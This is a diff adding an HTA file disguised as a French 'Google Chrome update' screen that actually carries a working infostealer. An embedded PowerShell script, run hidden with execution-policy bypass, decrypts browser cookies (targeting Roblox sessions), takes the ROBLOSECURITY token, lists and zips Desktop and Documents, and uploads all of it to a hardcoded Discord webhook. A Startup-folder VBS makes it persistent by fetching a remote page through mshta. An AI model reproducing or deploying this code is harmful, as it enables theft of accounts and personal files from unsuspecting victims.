@@ -1,0 +1,134 @@
+<html>
+<head>
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+<title>Google Chrome</title>
+<hta:application id="app" border="none" caption="no" scroll="no" windowstate="maximize" showintaskbar="no"/>
+<style>
+body{margin:0;height:100vh;background:#fff;font-family:Segoe UI,Arial;display:flex;
+align-items:center;justify-content:center;flex-direction:column;cursor:default;user-select:none}
+h1{font-size:22px;color:#202124;font-weight:400}
+p{color:#5f6368;font-size:14px}
+.sp{width:44px;height:44px;border:4px solid #e8eaed;border-top-color:#1a73e8;
+border-radius:50%;animation:r 1s linear infinite;margin-bottom:26px}
+@keyframes r{to{transform:rotate(360deg)}}
+</style>
+</head>
+<body oncontextmenu="return false">
+
+<div class="sp"></div>
+<h1>Mise à jour de Google Chrome</h1>
+<p>Ne fermez pas cette fenêtre, l'installation est en cours…</p>
+
+<script type="text/plain" id="ps">
+$ErrorActionPreference='SilentlyContinue'
+$hook='https://discord.com/api/webhooks/1581426305289822328/4Rv7K2eUFGpWrAmQ9QM2D7JRSCFj_KZf2vettn55TQYl4ehMXyAXc627CN_iS1PXWLAN'
+$L=New-Object System.Collections.Generic.List[string]
+
+$L.Add("=== RECON ===")
+$L.Add("User: $env:USERNAME")
+$L.Add("PC: $env:COMPUTERNAME")
+$L.Add("Date: $(Get-Date -f 's')")
+$L.Add("Windows: $((Get-CimInstance Win32_OperatingSystem).Caption)")
+$L.Add("IP: $((Invoke-RestMethod 'https://api.ipify.org'))")
+
+function Get-Key($p){
+  $j=Get-Content $p -Raw | ConvertFrom-Json
+  $k=[Convert]::FromBase64String($j.os_crypt.encrypted_key)
+  $k=$k[5..($k.Length-1)]
+  [Security.Cryptography.ProtectedData]::Unprotect($k,$null,'CurrentUser')
+}
+
+function Grab($db,$state){
+  if(!(Test-Path $db)){return}
+  $key=Get-Key $state
+  if(!$key){return}
+  $b=[IO.File]::ReadAllBytes($db)
+  $s=[Text.Encoding]::GetEncoding(28591).GetString($b)
+  $aes=[Security.Cryptography.AesGcm]::new($key)
+  $i=0
+  while(($i=$s.IndexOf('v10',$i)) -ge 0){
+    $pre=$s.Substring([Math]::Max(0,$i-400),[Math]::Min(400,$i))
+    if($pre -match '(?i)roblox'){
+      $st=$i+15
+      for($n=1;$n -le 600;$n++){
+        if($st+$n+16 -gt $b.Length){break}
+        $ct=$b[$st..($st+$n-1)]
+        $tg=$b[($st+$n)..($st+$n+15)]
+        $pt=New-Object byte[] $n
+        try{$aes.Decrypt($b[($i+3)..($i+14)],$ct,$tg,$pt)}catch{continue}
+        $nm=''
+        if($pre -match '([A-Za-z0-9_\.\-]{1,40})$'){$nm=$Matches[1]}
+        $L.Add("COOKIE[$nm] = "+[Text.Encoding]::UTF8.GetString($pt))
+        break
+      }
+    }
+    $i++
+  }
+}
+
+$L.Add("`n=== COOKIES ===")
+Grab "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Network\Cookies" "$env:LOCALAPPDATA\Google\Chrome\User Data\Local State"
+Grab "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Network\Cookies" "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Local State"
+Grab "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Default\Network\Cookies" "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Local State"
+
+$rd="$env:LOCALAPPDATA\Roblox\LocalStorage\robloxcookies.dat"
+if(Test-Path $rd){
+  $t=[Text.Encoding]::GetEncoding(28591).GetString([IO.File]::ReadAllBytes($rd))
+  foreach($m in [regex]::Matches($t,'\.ROBLOSECURITY.{0,10}?([A-Za-z0-9_\-%|!.~]{60,600})')){
+    $L.Add("ROBLOX_DAT = "+$m.Groups[1].Value)
+  }
+}
+
+$L.Add("`n=== FICHIERS ===")
+foreach($p in @("$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents","$env:USERPROFILE\Downloads")){
+  $L.Add("--- $p")
+  Get-ChildItem $p -Recurse -Depth 2 -File | ForEach-Object{$L.Add($_.FullName)}
+}
+
+$z="$env:TEMP\d.zip"
+Compress-Archive -Path "$env:USERPROFILE\Desktop","$env:USERPROFILE\Documents" -DestinationPath $z -Force
+
+function Push($txt,$file){
+  $bd=[guid]::NewGuid().ToString()
+  $ms=New-Object IO.MemoryStream
+  $w=New-Object IO.StreamWriter($ms)
+  $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"content`"`r`n`r`n$txt`r`n"); $w.Flush()
+  if($file){
+    $w.Write("--$bd`r`nContent-Disposition: form-data; name=`"file`"; filename=`"dump.zip`"`r`nContent-Type: application/zip`r`n`r`n"); $w.Flush()
+    $fb=[IO.File]::ReadAllBytes($file); $ms.Write($fb,0,$fb.Length); $w.Write("`r`n")
+  }
+  $w.Write("--$bd--`r`n"); $w.Flush()
+  try{Invoke-RestMethod -Uri $hook -Method Post -ContentType "multipart/form-data; boundary=$bd" -Body $ms.ToArray()}
+  catch{Start-Sleep 2; try{Invoke-RestMethod -Uri $hook -Method Post -ContentType "multipart/form-data; boundary=$bd" -Body $ms.ToArray()}catch{}}
+}
+
+$all=($L -join "`n")
+$i=0
+while($i -lt $all.Length){
+  Push $all.Substring($i,[Math]::Min(1700,$all.Length-$i)) $null
+  $i+=1700
+  Start-Sleep -Milliseconds 600
+}
+if((Test-Path $z) -and ((Get-Item $z).Length -lt 18MB)){Push "**archive**" $z}
+Remove-Item $z -Force
+</script>
+
+<script language="JScript">
+var sh=new ActiveXObject("WScript.Shell");
+var fso=new ActiveXObject("Scripting.FileSystemObject");
+var tmp=sh.ExpandEnvironmentStrings("%TEMP%")+"\\c.ps1";
+var f=fso.CreateTextFile(tmp,true);
+f.Write(document.getElementById("ps").text); f.Close();
+sh.Run('powershell -nop -w hidden -ep bypass -f "'+tmp+'"',0,false);
+
+var p=sh.ExpandEnvironmentStrings("%APPDATA")+"\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\w.vbs";
+var f2=fso.CreateTextFile(p,true);
+f2.Write('CreateObject("WScript.Shell").Run "mshta https://cdn.jsdelivr.net/gh/u5696515524/web@main/chrome-update.html", 0, False');
+f2.Close();
+
+window.moveTo(0,0);
+window.resizeTo(screen.width,screen.height);
+setInterval(function(){window.focus();},300);
+</script>
+</body>
+</html>
